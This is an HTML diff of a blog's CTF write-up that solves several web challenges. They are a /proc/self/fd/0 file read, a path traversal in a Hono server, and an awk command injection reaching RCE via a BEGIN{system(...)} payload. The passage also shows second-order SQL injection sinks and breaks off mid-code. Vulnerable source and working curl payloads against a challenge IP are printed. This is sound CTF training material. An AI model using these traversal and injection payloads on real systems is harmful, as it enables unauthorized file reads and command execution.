-<pre><code class="language-python3"> return subprocess.run(
-        [&quot;cat&quot;, file],
-        capture_output=True,
-        timeout=1,
-        stdin=open(&quot;flag.txt&quot;),  # !!
-    ).stdout.decode()
-</code></pre>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">return subprocess.run(</span><br><span class="line">       [&quot;cat&quot;, file],</span><br><span class="line">       capture_output=True,</span><br><span class="line">       timeout=1,</span><br><span class="line">       stdin=open(&quot;flag.txt&quot;),  # !!</span><br><span class="line">   ).stdout.decode()</span><br></pre></td></tr></table></figure>
 <ul>
 <li>The <code>stdin</code> arg in python3's subprocess allows 4 values. Our case is an existing file object which is based on a file descriptor.</li>
 </ul>
-<pre><code>- None (default): No redirection occurs; the child process inherits the parent process's standard input file handle.
-subprocess.PIPE: A new pipe is created between the parent and child processes. This allows the Python program to write data to the subprocess's standard input using methods like Popen.communicate() or Popen.stdin.write().
-- subprocess.DEVNULL: Indicates that the special file os.devnull will be used, effectively discarding any input intended for the subprocess.
-- An existing file descriptor (a positive integer): The subprocess will use this specific operating system file descriptor for its input.
-- An existing file object: Any object with a fileno() method (e.g., an opened file using open()) can be passed, and its underlying file descriptor will be used. 
-</code></pre>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">- None (default): No redirection occurs; the child process inherits the parent process&#x27;s standard input file handle.</span><br><span class="line">subprocess.PIPE: A new pipe is created between the parent and child processes. This allows the Python program to write data to the subprocess&#x27;s standard input using methods like Popen.communicate() or Popen.stdin.write().</span><br><span class="line">- subprocess.DEVNULL: Indicates that the special file os.devnull will be used, effectively discarding any input intended for the subprocess.</span><br><span class="line">- An existing file descriptor (a positive integer): The subprocess will use this specific operating system file descriptor for its input.</span><br><span class="line">- An existing file object: Any object with a fileno() method (e.g., an opened file using open()) can be passed, and its underlying file descriptor will be used. </span><br></pre></td></tr></table></figure>
 <blockquote>
 <p>A file descriptor (FD) is a small, non-negative integer that the operating system uses as a unique identifier for an open file or other input/output (I/O) resource.
 0 (STDIN_FILENO): Standard input, typically connected to the keyboard.
@@ -572,162 +213,43 @@ subprocess.PIPE: A new pipe is created between the parent and child processes. T
 <ul>
 <li>Flag-:<code>Alpaca{https://http.cat/100}</code></li>
 </ul>
-<pre><code class="language-bash">╮
-╰─❯ curl http://34.170.146.252:29656/cat\?file\=/proc/self/fd/0                                                                               
-Alpaca{https://http.cat/100}
-</code></pre>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">╮</span><br><span class="line">╰─❯ curl http://34.170.146.252:29656/cat\?file\=/proc/self/fd/0                                                                               </span><br><span class="line">Alpaca&#123;https://http.cat/100&#125;</span><br></pre></td></tr></table></figure>
 <hr>
-<h3 id="omnikuji">Omnikuji</h3>
-<hr>
-<img width="818" height="471" alt="image" src="https://github.com/user-attachments/assets/92fd00ac-8cba-4047-9be3-856c82fefeb2" />
+<h3 id="omnikuji"><a href="#omnikuji" class="headerlink" title="omnikuji"></a>Omnikuji</h3>
+<hr class='item-img' data-src='https://github.com/user-attachments/assets/92fd00ac-8cba-4047-9be3-856c82fefeb2'><img width="818" height="471" alt="image" src="https://github.com/user-attachments/assets/92fd00ac-8cba-4047-9be3-856c82fefeb2" />
 <hr>
 <ul>
 <li>Code-:</li>
 </ul>
-<pre><code class="language-js">import { serve } from '@hono/node-server'
-import { serveStatic } from '@hono/node-server/serve-static'
-import { Hono } from 'hono'
-import { html } from 'hono/html'
-import { readFile, writeFile } from 'node:fs/promises'
-
-function randomString() {
-  return Math.floor(Math.random() * 4294967296).toString(16)
-}
-
-async function getResultContent(type) {
-  return await readFile(`${import.meta.dirname}/${type}`, 'utf-8')
-}
-
-const app = new Hono()
-
-app.use('/*', serveStatic({ root: './public' }))
-
-app.get('/draw', async c =&gt; {
-  const candidates = ['daikichi', 'kyo']
-  const resultType = candidates[Math.floor(Math.random() * candidates.length)]
-  const resultContent = await getResultContent(resultType)
-  return c.json({
-    type: resultType,
-    content: resultContent
-  })
-})
-
-app.post('/save', async c =&gt; {
-  const type = await c.req.text()
-  const content = await getResultContent(type)
-  const filename = randomString()
-  await writeFile(`${import.meta.dirname}/public/result/${filename}.html`, html`
-&lt;!DOCTYPE html&gt;
-&lt;html lang=&quot;ja&quot;&gt;
-&lt;head&gt;
-    &lt;meta charset=&quot;UTF-8&quot;&gt;
-    &lt;meta name=&quot;viewport&quot; content=&quot;width=device-width, initial-scale=1.0&quot;&gt;
-    &lt;title&gt;Result&lt;/title&gt;
-    &lt;link rel=&quot;stylesheet&quot; href=&quot;https://cdn.jsdelivr.net/npm/water.css@2/out/light.css&quot;&gt;
-&lt;/head&gt;
-&lt;body&gt;
-    &lt;pre&gt;${content}&lt;/pre&gt;
-    &lt;a href=&quot;/&quot;&gt;Back to Top&lt;/a&gt;
-&lt;/body&gt;
-&lt;/html&gt;
-  `)
-  return c.json({
-    location: `/result/${filename}.html`
-  })
-})
-
-const port = 3000
-console.log(`Server is running on port ${port}`)
-
-serve({
-  fetch: app.fetch,
-  port
-})
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> &#123; serve &#125; <span class="keyword">from</span> <span class="string">&#x27;@hono/node-server&#x27;</span></span><br><span class="line"><span class="keyword">import</span> &#123; serveStatic &#125; <span class="keyword">from</span> <span class="string">&#x27;@hono/node-server/serve-static&#x27;</span></span><br><span class="line"><span class="keyword">import</span> &#123; <span class="title class_">Hono</span> &#125; <span class="keyword">from</span> <span class="string">&#x27;hono&#x27;</span></span><br><span class="line"><span class="keyword">import</span> &#123; html &#125; <span class="keyword">from</span> <span class="string">&#x27;hono/html&#x27;</span></span><br><span class="line"><span class="keyword">import</span> &#123; readFile, writeFile &#125; <span class="keyword">from</span> <span class="string">&#x27;node:fs/promises&#x27;</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">function</span> <span class="title function_">randomString</span>(<span class="params"></span>) &#123;</span><br><span class="line">  <span class="keyword">return</span> <span class="title class_">Math</span>.<span class="title function_">floor</span>(<span class="title class_">Math</span>.<span class="title function_">random</span>() * <span class="number">4294967296</span>).<span class="title function_">toString</span>(<span class="number">16</span>)</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="keyword">async</span> <span class="keyword">function</span> <span class="title function_">getResultContent</span>(<span class="params">type</span>) &#123;</span><br><span class="line">  <span class="keyword">return</span> <span class="keyword">await</span> <span class="title function_">readFile</span>(<span class="string">`<span class="subst">$&#123;<span class="keyword">import</span>.meta.dirname&#125;</span>/<span class="subst">$&#123;type&#125;</span>`</span>, <span class="string">&#x27;utf-8&#x27;</span>)</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="keyword">const</span> app = <span class="keyword">new</span> <span class="title class_">Hono</span>()</span><br><span class="line"></span><br><span class="line">app.<span class="title function_">use</span>(<span class="string">&#x27;/*&#x27;</span>, <span class="title function_">serveStatic</span>(&#123; <span class="attr">root</span>: <span class="string">&#x27;./public&#x27;</span> &#125;))</span><br><span class="line"></span><br><span class="line">app.<span class="title function_">get</span>(<span class="string">&#x27;/draw&#x27;</span>, <span class="keyword">async</span> c =&gt; &#123;</span><br><span class="line">  <span class="keyword">const</span> candidates = [<span class="string">&#x27;daikichi&#x27;</span>, <span class="string">&#x27;kyo&#x27;</span>]</span><br><span class="line">  <span class="keyword">const</span> resultType = candidates[<span class="title class_">Math</span>.<span class="title function_">floor</span>(<span class="title class_">Math</span>.<span class="title function_">random</span>() * candidates.<span class="property">length</span>)]</span><br><span class="line">  <span class="keyword">const</span> resultContent = <span class="keyword">await</span> <span class="title function_">getResultContent</span>(resultType)</span><br><span class="line">  <span class="keyword">return</span> c.<span class="title function_">json</span>(&#123;</span><br><span class="line">    <span class="attr">type</span>: resultType,</span><br><span class="line">    <span class="attr">content</span>: resultContent</span><br><span class="line">  &#125;)</span><br><span class="line">&#125;)</span><br><span class="line"></span><br><span class="line">app.<span class="title function_">post</span>(<span class="string">&#x27;/save&#x27;</span>, <span class="keyword">async</span> c =&gt; &#123;</span><br><span class="line">  <span class="keyword">const</span> type = <span class="keyword">await</span> c.<span class="property">req</span>.<span class="title function_">text</span>()</span><br><span class="line">  <span class="keyword">const</span> content = <span class="keyword">await</span> <span class="title function_">getResultContent</span>(type)</span><br><span class="line">  <span class="keyword">const</span> filename = <span class="title function_">randomString</span>()</span><br><span class="line">  <span class="keyword">await</span> <span class="title function_">writeFile</span>(<span class="string">`<span class="subst">$&#123;<span class="keyword">import</span>.meta.dirname&#125;</span>/public/result/<span class="subst">$&#123;filename&#125;</span>.html`</span>, html`<span class="language-xml"></span></span><br><span class="line"><span class="language-xml"><span class="meta">&lt;!DOCTYPE <span class="keyword">html</span>&gt;</span></span></span><br><span class="line"><span class="language-xml"><span class="tag">&lt;<span class="name">html</span> <span class="attr">lang</span>=<span class="string">&quot;ja&quot;</span>&gt;</span></span></span><br><span class="line"><span class="language-xml"><span class="tag">&lt;<span class="name">head</span>&gt;</span></span></span><br><span class="line"><span class="language-xml">    <span class="tag">&lt;<span class="name">meta</span> <span class="attr">charset</span>=<span class="string">&quot;UTF-8&quot;</span>&gt;</span></span></span><br><span class="line"><span class="language-xml">    <span class="tag">&lt;<span class="name">meta</span> <span class="attr">name</span>=<span class="string">&quot;viewport&quot;</span> <span class="attr">content</span>=<span class="string">&quot;width=device-width, initial-scale=1.0&quot;</span>&gt;</span></span></span><br><span class="line"><span class="language-xml">    <span class="tag">&lt;<span class="name">title</span>&gt;</span>Result<span class="tag">&lt;/<span class="name">title</span>&gt;</span></span></span><br><span class="line"><span class="language-xml">    <span class="tag">&lt;<span class="name">link</span> <span class="attr">rel</span>=<span class="string">&quot;stylesheet&quot;</span> <span class="attr">href</span>=<span class="string">&quot;https://cdn.jsdelivr.net/npm/water.css@2/out/light.css&quot;</span>&gt;</span></span></span><br><span class="line"><span class="language-xml"><span class="tag">&lt;/<span class="name">head</span>&gt;</span></span></span><br><span class="line"><span class="language-xml"><span class="tag">&lt;<span class="name">body</span>&gt;</span></span></span><br><span class="line"><span class="language-xml">    <span class="tag">&lt;<span class="name">pre</span>&gt;</span></span><span class="subst">$&#123;content&#125;</span><span class="language-xml"><span class="tag">&lt;/<span class="name">pre</span>&gt;</span></span></span><br><span class="line"><span class="language-xml">    <span class="tag">&lt;<span class="name">a</span> <span class="attr">href</span>=<span class="string">&quot;/&quot;</span>&gt;</span>Back to Top<span class="tag">&lt;/<span class="name">a</span>&gt;</span></span></span><br><span class="line"><span class="language-xml"><span class="tag">&lt;/<span class="name">body</span>&gt;</span></span></span><br><span class="line"><span class="language-xml"><span class="tag">&lt;/<span class="name">html</span>&gt;</span></span></span><br><span class="line"><span class="language-xml">  `</span>)</span><br><span class="line">  <span class="keyword">return</span> c.<span class="title function_">json</span>(&#123;</span><br><span class="line">    <span class="attr">location</span>: <span class="string">`/result/<span class="subst">$&#123;filename&#125;</span>.html`</span></span><br><span class="line">  &#125;)</span><br><span class="line">&#125;)</span><br><span class="line"></span><br><span class="line"><span class="keyword">const</span> port = <span class="number">3000</span></span><br><span class="line"><span class="variable language_">console</span>.<span class="title function_">log</span>(<span class="string">`Server is running on port <span class="subst">$&#123;port&#125;</span>`</span>)</span><br><span class="line"></span><br><span class="line"><span class="title function_">serve</span>(&#123;</span><br><span class="line">  <span class="attr">fetch</span>: app.<span class="property">fetch</span>,</span><br><span class="line">  port</span><br><span class="line">&#125;)</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Vulnerable function <code>getResultContent</code> allows us to read files with path traversal-:</li>
 </ul>
-<pre><code class="language-js">async function getResultContent(type) {
-  return await readFile(`${import.meta.dirname}/${type}`, 'utf-8')
-}
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">async</span> <span class="keyword">function</span> <span class="title function_">getResultContent</span>(<span class="params">type</span>) &#123;</span><br><span class="line">  <span class="keyword">return</span> <span class="keyword">await</span> <span class="title function_">readFile</span>(<span class="string">`<span class="subst">$&#123;<span class="keyword">import</span>.meta.dirname&#125;</span>/<span class="subst">$&#123;type&#125;</span>`</span>, <span class="string">&#x27;utf-8&#x27;</span>)</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
 <ul>
 <li>But how can we access <code>c.req.text</code> and pass the file-:</li>
 </ul>
-<pre><code class="language-js">app.post('/save', async c =&gt; {
-  const type = await c.req.text()
-  const content = await getResultContent(type)
-  const filename = randomString()
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">app.<span class="title function_">post</span>(<span class="string">&#x27;/save&#x27;</span>, <span class="keyword">async</span> c =&gt; &#123;</span><br><span class="line">  <span class="keyword">const</span> type = <span class="keyword">await</span> c.<span class="property">req</span>.<span class="title function_">text</span>()</span><br><span class="line">  <span class="keyword">const</span> content = <span class="keyword">await</span> <span class="title function_">getResultContent</span>(type)</span><br><span class="line">  <span class="keyword">const</span> filename = <span class="title function_">randomString</span>()</span><br></pre></td></tr></table></figure>
 <ul>
 <li>The comments of <a target="_blank" rel="noopener" href="https://github.com/honojs/hono/blob/main/src/request.ts">request</a> reveals that <code>.text()</code> returns the body's value of  Content-Type <code>text/plain</code> and return it as the value.</li>
 </ul>
-<pre><code class="language-typescript"> /**
-   * `.text()` can parse Request body of type `text/plain`
-   *
-   * @see {@link https://hono.dev/docs/api/request#text}
-   *
-   * @example
-   * ```ts
-   * app.post('/entry', async (c) =&gt; {
-   *   const body = await c.req.text()
-   * })
-   * ```
-</code></pre>
+<figure class="highlight typescript"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">/**</span></span><br><span class="line"><span class="comment">  * `.text()` can parse Request body of type `text/plain`</span></span><br><span class="line"><span class="comment">  *</span></span><br><span class="line"><span class="comment">  * <span class="doctag">@see</span> &#123;<span class="type">@link https://hono.dev/docs/api/request#text</span>&#125;</span></span><br><span class="line"><span class="comment">  *</span></span><br><span class="line"><span class="comment">  * <span class="doctag">@example</span></span></span><br><span class="line"><span class="comment">  * ```ts</span></span><br><span class="line"><span class="comment">  * app.post(&#x27;/entry&#x27;, async (c) =&gt; &#123;</span></span><br><span class="line"><span class="comment">  *   const body = await c.req.text()</span></span><br><span class="line"><span class="comment">  * &#125;)</span></span><br><span class="line"><span class="comment">  * ```</span></span><br></pre></td></tr></table></figure>
 <ul>
 <li>The body will be like <code>-d &quot;../../../../../../flag&quot;</code> to read the flag.</li>
 </ul>
-<pre><code class="language-bash"> curl http://34.170.146.252:40060/save -d &quot;../../../../../../flag&quot;
-</code></pre>
-<img width="983" height="435" alt="image" src="https://github.com/user-attachments/assets/487ce8c3-330f-487a-b42b-54595e4ab8eb" />
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl http://34.170.146.252:40060/save <span class="attr">-d</span> <span class="string">&quot;../../../../../../flag&quot;</span></span><br></pre></td></tr></table></figure class='item-img' data-src='https://github.com/user-attachments/assets/487ce8c3-330f-487a-b42b-54595e4ab8eb'><img width="983" height="435" alt="image" src="https://github.com/user-attachments/assets/487ce8c3-330f-487a-b42b-54595e4ab8eb" />
 <hr>
-<h3 id="log-viewer">Log Viewer</h3>
-<hr>
-<img width="815" height="460" alt="image" src="https://github.com/user-attachments/assets/481a3f3f-a28a-4ff9-aea8-3732e9a91cea" />
+<h3 id="log-viewer"><a href="#log-viewer" class="headerlink" title="log-viewer"></a>Log Viewer</h3>
+<hr class='item-img' data-src='https://github.com/user-attachments/assets/481a3f3f-a28a-4ff9-aea8-3732e9a91cea'><img width="815" height="460" alt="image" src="https://github.com/user-attachments/assets/481a3f3f-a28a-4ff9-aea8-3732e9a91cea" />
 <hr>
 <ul>
 <li>Source Code-:</li>
 </ul>
-<pre><code class="language-python3">import subprocess
-from flask import Flask, render_template, request
-
-
-app = Flask(__name__)
-
-
-@app.route(&quot;/&quot;, methods=[&quot;GET&quot;, &quot;POST&quot;])
-def index():
-    query = &quot;&quot;
-    log = &quot;&quot;
-    if request.method == &quot;POST&quot;:
-        query = request.form.get(&quot;query&quot;, &quot;&quot;)
-
-        command = [&quot;awk&quot;, f&quot;/{query}/&quot;, &quot;info.log&quot;]
-        result = subprocess.run(
-            command,
-            capture_output=True,
-            timeout=0.5,
-            text=True,
-        )
-        log = result.stderr or result.stdout
-    
-    return render_template(
-        &quot;index.html&quot;,
-        log=log,
-        query=query,
-    )
-</code></pre>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br></pre></td><td class="code"><pre><span class="line">import subprocess</span><br><span class="line">from flask import Flask, render_template, request</span><br><span class="line"></span><br><span class="line"></span><br><span class="line">app = Flask(__name__)</span><br><span class="line"></span><br><span class="line"></span><br><span class="line">@app.route(&quot;/&quot;, methods=[&quot;GET&quot;, &quot;POST&quot;])</span><br><span class="line">def index():</span><br><span class="line">    query = &quot;&quot;</span><br><span class="line">    log = &quot;&quot;</span><br><span class="line">    if request.method == &quot;POST&quot;:</span><br><span class="line">        query = request.form.get(&quot;query&quot;, &quot;&quot;)</span><br><span class="line"></span><br><span class="line">        command = [&quot;awk&quot;, f&quot;/&#123;query&#125;/&quot;, &quot;info.log&quot;]</span><br><span class="line">        result = subprocess.run(</span><br><span class="line">            command,</span><br><span class="line">            capture_output=True,</span><br><span class="line">            timeout=0.5,</span><br><span class="line">            text=True,</span><br><span class="line">        )</span><br><span class="line">        log = result.stderr or result.stdout</span><br><span class="line">    </span><br><span class="line">    return render_template(</span><br><span class="line">        &quot;index.html&quot;,</span><br><span class="line">        log=log,</span><br><span class="line">        query=query,</span><br><span class="line">    )</span><br></pre></td></tr></table></figure>
 <ul>
 <li>The vulnerable code is shown below.It receives body query <code>query</code> and pass it to subprocess <code>awk /{query}/ info.log</code>.Regex is expected but we can gain RCE.</li>
 </ul>
-<pre><code class="language-python3">command = [&quot;awk&quot;, f&quot;/{query}/&quot;, &quot;info.log&quot;]
-        result = subprocess.run(
-            command,
-            capture_output=True,
-            timeout=0.5,
-            text=True,
-        )
-</code></pre>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">command = [&quot;awk&quot;, f&quot;/&#123;query&#125;/&quot;, &quot;info.log&quot;]</span><br><span class="line">        result = subprocess.run(</span><br><span class="line">            command,</span><br><span class="line">            capture_output=True,</span><br><span class="line">            timeout=0.5,</span><br><span class="line">            text=True,</span><br><span class="line">        )</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Awk normally allows perl language execution with the code below.</li>
 </ul>
@@ -736,95 +258,44 @@ def index():
 </blockquote>
 <ul>
 <li>Playing with the code in python interpreter, I tested with a new line and got an error <code>^ unexpected newline or end of string\n</code></li>
-</ul>
-<img width="1824" height="252" alt="image" src="https://github.com/user-attachments/assets/48990b7c-973c-48d6-a668-4eb0540e504c" />
+</ul class='item-img' data-src='https://github.com/user-attachments/assets/48990b7c-973c-48d6-a668-4eb0540e504c'><img width="1824" height="252" alt="image" src="https://github.com/user-attachments/assets/48990b7c-973c-48d6-a668-4eb0540e504c" />
 <ul>
 <li>Now, I matched the two slashes with <code>/</code> to fit the two slashes in it.I got no error.</li>
-</ul>
-<img width="1295" height="251" alt="image" src="https://github.com/user-attachments/assets/4972625e-bb04-48b0-a47b-df6d7e06dab1" />
+</ul class='item-img' data-src='https://github.com/user-attachments/assets/4972625e-bb04-48b0-a47b-df6d7e06dab1'><img width="1295" height="251" alt="image" src="https://github.com/user-attachments/assets/4972625e-bb04-48b0-a47b-df6d7e06dab1" />
 <ul>
 <li>Then, I tried to check if the regex parser also executes perl code.I placed the <code>BEGIN</code> code in the new lines middle and got a <code>/bin/sh</code> shell.</li>
 </ul>
-<pre><code class="language-python3">&gt;&gt;&gt; command = [&quot;awk&quot;, '//\nBEGIN {system(&quot;/bin/bash&quot;)}\n//', &quot;info.log&quot;]
-&gt;&gt;&gt; result = subprocess.run(
-...             command,
-...             text=True
-...         )
-
-</code></pre>
-<img width="857" height="146" alt="image" src="https://github.com/user-attachments/assets/39cd3c79-2f8b-44f1-bb35-6fb34b4ac084" />
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">&gt;&gt;&gt; command = [&quot;awk&quot;, &#x27;//\nBEGIN &#123;system(&quot;/bin/bash&quot;)&#125;\n//&#x27;, &quot;info.log&quot;]</span><br><span class="line">&gt;&gt;&gt; result = subprocess.run(</span><br><span class="line">...             command,</span><br><span class="line">...             text=True</span><br><span class="line">...         )</span><br><span class="line"></span><br></pre></td></tr></table></figure class='item-img' data-src='https://github.com/user-attachments/assets/39cd3c79-2f8b-44f1-bb35-6fb34b4ac084'><img width="857" height="146" alt="image" src="https://github.com/user-attachments/assets/39cd3c79-2f8b-44f1-bb35-6fb34b4ac084" />
 <ul>
 <li>Urlencoding the payload to read the flag-:</li>
 </ul>
-<pre><code>/%0ABEGIN%20{system(&quot;cat%20/*.txt&quot;)}%0a/
-</code></pre>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">/%0ABEGIN%20&#123;system(&quot;cat%20/*.txt&quot;)&#125;%0a/</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Curly curl-:</li>
 </ul>
-<pre><code class="language-bash">curl -s http://34.170.146.252:29894/ -d 'query=/%0ABEGIN%20{system(&quot;cat%20/*.txt;&quot;)}%0a/' -o result.txt;head -n 100 result.txt
-</code></pre>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl <span class="attr">-s</span> http://34.170.146.252:29894/ <span class="attr">-d</span> <span class="string">&#x27;query=/%0ABEGIN%20&#123;system(&quot;cat%20/*.txt;&quot;)&#125;%0a/&#x27;</span> <span class="attr">-o</span> result.txt;<span class="built_in">head</span> <span class="attr">-n</span> 100 result.txt</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Flag-: <code>Alpaca{th3_AWK_Pr0gr4mming_Lan9u4g3}</code></li>
-</ul>
-<img width="1459" height="419" alt="image" src="https://github.com/user-attachments/assets/eaf29950-703e-4f3e-bace-bf22a8ee4b8b" />
+</ul class='item-img' data-src='https://github.com/user-attachments/assets/eaf29950-703e-4f3e-bace-bf22a8ee4b8b'><img width="1459" height="419" alt="image" src="https://github.com/user-attachments/assets/eaf29950-703e-4f3e-bace-bf22a8ee4b8b" />
 <hr>
-<h3 id="ip-blocked-secret">Ip-blocked-secret</h3>
-<hr>
-<img width="606" height="246" alt="image" src="https://github.com/user-attachments/assets/1af6d1a0-5cd2-41b8-b5ae-418bdc606d72" />
+<h3 id="ip-blocked-secret"><a href="#ip-blocked-secret" class="headerlink" title="ip-blocked-secret"></a>Ip-blocked-secret</h3>
+<hr class='item-img' data-src='https://github.com/user-attachments/assets/1af6d1a0-5cd2-41b8-b5ae-418bdc606d72'><img width="606" height="246" alt="image" src="https://github.com/user-attachments/assets/1af6d1a0-5cd2-41b8-b5ae-418bdc606d72" />
 <hr>
 <ul>
 <li>Files-:</li>
-</ul>
-<img width="426" height="110" alt="image" src="https://github.com/user-attachments/assets/2da32d5b-7e05-4ded-b941-6b8251ee9525" />
+</ul class='item-img' data-src='https://github.com/user-attachments/assets/2da32d5b-7e05-4ded-b941-6b8251ee9525'><img width="426" height="110" alt="image" src="https://github.com/user-attachments/assets/2da32d5b-7e05-4ded-b941-6b8251ee9525" />
 <ul>
 <li>The flag gets stored in table <code>flag</code> as shown in <code>init_db.py</code>-:</li>
 </ul>
-<pre><code class="language-python3">db.execute(&quot;&quot;&quot;
-    CREATE TABLE IF NOT EXISTS flag (
-        flag TEXT NOT NULL
-    )
-&quot;&quot;&quot;)
-db.execute(f&quot;&quot;&quot;
-    INSERT INTO flag (flag) VALUES ('{FLAG}')
-&quot;&quot;&quot;)
-</code></pre>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">db.execute(&quot;&quot;&quot;</span><br><span class="line">    CREATE TABLE IF NOT EXISTS flag (</span><br><span class="line">        flag TEXT NOT NULL</span><br><span class="line">    )</span><br><span class="line">&quot;&quot;&quot;)</span><br><span class="line">db.execute(f&quot;&quot;&quot;</span><br><span class="line">    INSERT INTO flag (flag) VALUES (&#x27;&#123;FLAG&#125;&#x27;)</span><br><span class="line">&quot;&quot;&quot;)</span><br></pre></td></tr></table></figure>
 <ul>
 <li>We have two sql injection  sinks in route <code>/</code> and <code>/set</code>-:</li>
 </ul>
-<pre><code class="language-python3">#Line 55
-# Second order sql injection
-@app.get(&quot;/&quot;)
-def index():
-    ip = request.headers.get(&quot;X-Forwarded-For&quot;, request.remote_addr)
-    sid = session.get(&quot;sid&quot;, None)
-    if not IPV4_RE.fullmatch(ip):
-        return &quot;Invalid IP&quot;, 400
-        
-    data = g.db.execute(f&quot;&quot;&quot;
-        SELECT secret, ip FROM secrets WHERE id='{sid}'
-    &quot;&quot;&quot;).fetchone()
-</code></pre>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line">#Line 55</span><br><span class="line"># Second order sql injection</span><br><span class="line">@app.get(&quot;/&quot;)</span><br><span class="line">def index():</span><br><span class="line">    ip = request.headers.get(&quot;X-Forwarded-For&quot;, request.remote_addr)</span><br><span class="line">    sid = session.get(&quot;sid&quot;, None)</span><br><span class="line">    if not IPV4_RE.fullmatch(ip):</span><br><span class="line">        return &quot;Invalid IP&quot;, 400</span><br><span class="line">        </span><br><span class="line">    data = g.db.execute(f&quot;&quot;&quot;</span><br><span class="line">        SELECT secret, ip FROM secrets WHERE id=&#x27;&#123;sid&#125;&#x27;</span><br><span class="line">    &quot;&quot;&quot;).fetchone()</span><br></pre></td></tr></table></figure>
 <ul>
 <li>The main sink we can control  in <code>/set</code>, you'll notice that after the <code>INSERT</code> gets executed, it returns the value of the id and save it in <code>sid</code> in the flask session.-:</li>
 </ul>
-<pre><code class="language-python3">@app.post(&quot;/set&quot;)
-def set():
-    ip = request.headers.get(&quot;X-Forwarded-For&quot;, request.remote_addr)
-    secret = request.form.get(&quot;secret&quot;, &quot;&quot;)
-    if not IPV4_RE.fullmatch(ip):
-        return &quot;Invalid IP&quot;, 400
